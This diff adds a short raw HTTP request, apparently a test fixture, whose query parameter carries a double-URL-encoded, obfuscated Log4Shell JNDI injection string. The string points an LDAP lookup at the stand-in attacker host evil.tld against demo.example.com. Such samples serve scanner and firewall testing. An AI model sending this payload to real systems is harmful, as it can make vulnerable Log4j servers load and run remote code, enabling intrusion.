@@ -1,0 +1,4 @@
+GET /a?data=%2524%257B%2524%257Blower%253Aj%257Dndi%253Aldap%253A%252F%252Fevil.tld%252Fa%257D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
